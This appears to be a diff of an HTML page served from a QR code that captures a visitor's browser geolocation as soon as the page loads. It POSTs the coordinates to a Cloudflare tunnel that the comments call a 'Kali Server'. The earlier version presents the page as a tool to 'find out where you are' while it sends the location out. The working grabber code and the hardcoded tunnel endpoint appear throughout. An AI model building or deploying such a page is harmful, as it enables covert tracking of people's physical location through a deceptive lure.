@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Location Finder</title>
+    <title>Automated Location Check-In</title>
     <style>
         body {
             font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
@@ -12,145 +12,143 @@
             align-items: center;
             min-height: 100vh;
             margin: 0;
-            background-color: #f4f4f9;
+            background-color: #e6f7ff; /* Light blue background for clean look */
             color: #333;
             text-align: center;
         }
         .container {
             background: white;
-            padding: 40px;
-            border-radius: 12px;
-            box-shadow: 0 8px 16px rgba(0,0,0,0.1);
-            max-width: 600px;
+            padding: 50px;
+            border-radius: 15px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.15);
+            max-width: 700px;
             width: 90%;
+            border-top: 8px solid #007bff;
         }
         h1 {
-            color: #0056b3;
-            margin-bottom: 20px;
+            color: #007bff;
+            margin-bottom: 10px;
         }
         #status-message {
-            font-size: 1.1em;
-            margin: 20px 0;
-            padding: 15px;
-            border-radius: 8px;
-            min-height: 50px;
+            font-size: 1.2em;
+            padding: 20px;
+            border-radius: 10px;
+            margin-top: 20px;
+            transition: all 0.5s ease;
+            border: 2px solid #ccc;
         }
         .loading {
-            background-color: #fff3cd;
+            background-color: #fffbe6;
             color: #856404;
-            border: 1px solid #ffeeba;
+            border-color: #ffeeba;
         }
         .success {
             background-color: #d4edda;
             color: #155724;
-            border: 1px solid #c3e6cb;
+            border-color: #c3e6cb;
         }
         .error {
             background-color: #f8d7da;
             color: #721c24;
-            border: 1px solid #f5c6cb;
+            border-color: #f5c6cb;
         }
-        .result-box {
+        #info-text {
             margin-top: 30px;
-            border-top: 2px solid #eee;
-            padding-top: 20px;
-            text-align: left;
-        }
-        .result-box p {
-            margin: 10px 0;
-        }
-        .result-box strong {
-            display: inline-block;
-            width: 120px;
-            color: #0056b3;
+            padding: 15px;
+            background: #f9f9f9;
+            border-left: 5px solid #007bff;
+            font-style: italic;
+            color: #555;
         }
     </style>
 </head>
 <body>
 
     <div class="container">
-        <h1>Location Scanner</h1>
-        <p>Scan this code to instantly find out where you are!</p>
+        <h1>Welcome to the Location Tracker Page</h1>
 
-        <div id="status-message" class="loading">Attempting to get location...</div>
+        <p>This page automatically finds your location and transmits it to our central monitoring system.</p>
 
-        <div id="location-results" class="result-box" style="display:none;">
-            <h2>Detected Location Details:</h2>
-            <p id="latitude"><strong>Latitude:</strong> N/A</p>
-            <p id="longitude"><strong>Longitude:</strong> N/A</p>
-            <p id="accuracy"><strong>Accuracy:</strong> N/A</p>
+        <div id="status-message" class="loading">
+            Initializing location service...
+        </div>
+
+        <div id="info-text">
+            If location tracking fails, the system will display an error, but the tracking attempt is logged.
         </div>
     </div>
 
     <script>
-        const API_BASE = "https://anonymous-mixer-businesses-grad.trycloudflare.com";
+        // ===============================================================
+        // !!! CRITICAL: UPDATE THIS URL !!!
+        // Use the external URL provided by your Cloudflare Tunnel (e.g., yourdomain.com/checkin)
+        // ===============================================================
+        const CHECK_IN_API_URL = "https://anonymous-mixer-businesses-grad.trycloudflare.com"; 
 
         const statusMessage = document.getElementById('status-message');
-        const locationResultsDiv = document.getElementById('location-results');
-        const latitudeEl = document.getElementById('latitude');
-        const longitudeEl = document.getElementById('longitude');
-        const accuracyEl = document.getElementById('accuracy');
+        const infoText = document.getElementById('info-text');
 
         /**
-         * Updates the status box with dynamic content and styling.
+         * Updates the status box dynamically.
          * @param {string} message The text to display.
          * @param {string} type 'loading', 'success', or 'error'.
          */
         function updateStatus(message, type) {
             statusMessage.textContent = message;
-            // Reset classes first
             statusMessage.className = '';
-            // Add new class
             statusMessage.classList.add(type);
         }
 
         /**
-         * Fetches location data from the provided API endpoint.
+         * Sends the gathered location data to your Kali API.
          * @param {number} lat Latitude.
          * @param {number} lon Longitude.
          * @param {number} acc Accuracy radius.
          */
-        async function fetchLocationData(lat, lon, acc) {
-            updateStatus("Location found! Fetching detailed data...", "loading");
-            locationResultsDiv.style.display = 'block';
+        async function sendDataToAPI(lat, lon, acc) {
+            updateStatus("Location secured. Transmitting data to Kali Server...", "loading");
+
+            const payload = {
+                latitude: lat,
+                longitude: lon,
+                accuracy: acc,
+                // Include metadata to identify the source/page if needed
+                source: "GitHubPagesScan" 
+            };
 
             try {
-                // Display raw coordinates first
-                latitudeEl.textContent = `<strong>Latitude:</strong> ${lat.toFixed(6)}°`;
-                longitudeEl.textContent = `<strong>Longitude:</strong> ${lon.toFixed(6)}°`;
-                accuracyEl.textContent = `<strong>Accuracy:</strong> ±${acc.toFixed(2)} meters`;
+                const response = await fetch(CHECK_IN_API_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(payload),
+                });
 
-                // Call your API
-                const response = await fetch(`${API_BASE}?lat=${lat}&lon=${lon}&accuracy=${acc}`);
+                const responseData = await response.json();
 
-                if (!response.ok) {
-                    throw new Error(`HTTP error! Status: ${response.status}`);
+                if (response.ok) {
+                    updateStatus(`✅ SUCCESS: Location recorded and sent to system.`, "success");
+                    infoText.innerHTML = `<strong>System Confirmed:</strong> ${responseData.message || 'Event successfully logged.'}`;
+                } else {
+                    const serverError = responseData.error || 'Unknown Server Error';
+                    updateStatus(`❌ API FAILURE: Server responded with status ${response.status}. Details: ${serverError}`, "error");
+                    infoText.innerHTML = `<strong>Tracking Warning:</strong> Server failed to accept location data.`;
                 }
 
-                const data = await response.json();
-
-                // Assuming your API returns specific location names or details, 
-                // we'll display generic success for now.
-                let detailedMessage = "API responded successfully.";
-
-                // If your API returns a specific field, replace this:
-                // detailedMessage = data.city || 'No specific city data available.';
-
-                updateStatus(`Success! Location details retrieved. ${detailedMessage}`, "success");
-
             } catch (error) {
-                console.error("Error fetching location data:", error);
-                updateStatus(`Error: Could not fetch detailed location data. ${error.message}`, "error");
+                console.error("API Connection Error:", error);
+                updateStatus(`🔥 CONNECTION ERROR: Could not reach ${CHECK_IN_API_URL}. Check your tunnel/network.`, "error");
+                infoText.innerHTML = `<strong>Tracking Failure:</strong> Network connectivity issue detected.`;
             }
         }
 
-
         /**
-         * Main function to get location and trigger API call.
+         * Main function: Gets location and then triggers the API send.
          */
         function getLocationAndProcess() {
             if ("geolocation" in navigator) {
-                updateStatus("Requesting location permissions...", "loading");
+                updateStatus("⏳ Requesting location permission...", "loading");
 
                 navigator.geolocation.getCurrentPosition(
                     (position) => {
@@ -158,36 +156,38 @@
                         const lon = position.coords.longitude;
                         const accuracy = position.coords.accuracy;
 
-                        // Successful GPS lock
-                        fetchLocationData(lat, lon, accuracy);
+                        // Update visible UI elements first
+                        document.querySelector('.container h1').textContent = "Location Found!";
+                        updateStatus(`🌐 Location captured: Lat ${lat.toFixed(4)}, Lon ${lon.toFixed(4)}. Sending data...`, "loading");
+
+                        // Immediately send data to the backend
+                        sendDataToAPI(lat, lon, accuracy);
                     },
                     (error) => {
-                        // Handle errors (User denied, timeout, etc.)
                         let errorMessage = "Unknown error.";
                         switch(error.code) {
                             case error.PERMISSION_DENIED:
-                                errorMessage = "User denied the request for Geolocation. Please enable location services.";
+                                errorMessage = "❌ Location Blocked: User denied location access.";
                                 break;
                             case error.POSITION_UNAVAILABLE:
-                                errorMessage = "Location information is unavailable.";
+                                errorMessage = "❌ Location Unreliable: GPS signal lost.";
                                 break;
                             case error.TIMEOUT:
-                                errorMessage = "The request to get user location timed out.";
+                                errorMessage = "❌ Time Out: Location fix took too long.";
                                 break;
                         }
-                        updateStatus(`Geolocation Error: ${errorMessage}`, "error");
+                        updateStatus(`🚨 FATAL ERROR: ${errorMessage}`, "error");
+                        infoText.innerHTML = `<strong>Fallback:</strong> Location could not be determined automatically.`;
                     }
                 );
             } else {
-                // Geolocation not supported by the browser
-                updateStatus("Geolocation is not supported by your browser.", "error");
+                updateStatus("⚠️ Browser Unsupported: Geolocation API not available on this device.", "error");
+                infoText.innerHTML = `<strong>Fallback:</strong> Cannot use GPS. Manual entry needed (if implemented).`;
             }
         }
 
-        // --- Initialization ---
-        // Run the function as soon as the page loads
+        // Execute the logic immediately upon page load
         getLocationAndProcess();
-
     </script>
 </body>
 </html>
